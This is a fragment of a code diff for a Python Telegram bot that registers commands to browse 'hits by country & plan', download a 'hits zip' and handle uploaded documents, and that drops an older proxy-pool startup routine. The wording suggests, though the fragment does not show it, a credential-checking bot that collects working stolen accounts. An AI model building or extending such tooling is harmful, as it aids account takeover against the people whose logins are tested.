+        BotCommand("accounts", "Browse hits by country & plan"),
+        BotCommand("stats", "Store counts"),
+        BotCommand("zip", "Download latest hits zip"),
+        BotCommand("auth", "Developer API auth"),
+        BotCommand("help", "Command list"),
+    ])
 
 
-async def main() -> None:
-    warm_binaries()
-    srv = await start_health_server()
-    try:
-        await app.start()
-        await register_bot_commands()
-        live = await asyncio.to_thread(PROXY_POOL.refresh, False)
-        log.info(
-            "Online | region=%s | api=%s | live=%s | js=%s",
-            RENDER_REGION,
-            PROXY_POOL.active_api,
-            live,
-            YTDLP_JS_RUNTIME,
-        )
-        await asyncio.Event().wait()
-    finally:
-        try:
-            await app.stop()
-        except Exception:
-            pass
-        if srv:
-            srv.close()
-            await srv.wait_closed()
+def main() -> None:
+    if not BOT_TOKEN:
+        raise RuntimeError("BOT_TOKEN is required")
+    app = Application.builder().token(BOT_TOKEN).post_init(post_init).build()
+    app.add_handler(CommandHandler("start", cmd_start))
+    app.add_handler(CommandHandler("help", cmd_help))
+    app.add_handler(CommandHandler("stats", cmd_stats))
+    app.add_handler(CommandHandler("zip", cmd_zip))
+    app.add_handler(CommandHandler("accounts", cmd_accounts))
+    app.add_handler(CommandHandler("auth", cmd_auth))
+    app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_auth_text))
+    app.add_handler(CallbackQueryHandler(on_callback))
+    app.run_polling(drop_pending_updates=True)
 
 
 if __name__ == "__main__":
-    try:
-        asyncio.run(main())
-    except KeyboardInterrupt:
-        pass
-    except Exception:
-        log.critical("Fatal error:\n%s", traceback.format_exc())
-        raise SystemExit(1)
+    main()
